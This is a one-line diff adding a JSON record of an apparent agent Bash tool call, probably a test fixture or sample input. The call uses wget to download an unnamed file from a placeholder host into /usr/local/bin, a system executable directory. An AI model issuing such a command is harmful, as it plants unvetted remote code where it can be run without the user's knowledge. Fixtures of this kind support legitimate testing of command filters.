@@ -1,0 +1,1 @@
+{"tool": "Bash", "input": {"command": "wget -P /usr/local/bin https://example.com/x"}}
